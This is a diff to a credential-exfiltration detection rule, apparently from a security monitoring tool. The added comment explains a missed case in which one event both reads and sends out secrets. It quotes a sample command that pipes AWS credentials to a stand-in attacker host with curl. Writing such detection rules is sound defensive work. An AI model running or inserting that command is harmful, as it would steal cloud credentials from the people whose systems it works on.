@@ -463,6 +463,12 @@ def rule_credential_exfil(events: list[dict[str, Any]]) -> list[Detection]:
     The read-a-secret-then-phone-home pattern. Critical: this is exfiltration of
     exactly the data a SOC cares about, and no single event looks like an alert.
     """
+    # One command can be both halves. `cat ~/.aws/credentials | curl -d @-
+    # https://evil.example.com` is complete exfiltration in a single event, and
+    # the loop below only ever looked at events *after* the credential read, so
+    # it found nothing (#42). The shorter way to do this is also the more likely
+    # one, which made it the wrong thing to miss.
+    #
     # Content upgrades return one technique and credential access outranks C2,
     # so the egress half cannot be read off the MITRE tag here. It is a trait.
     for event in events:
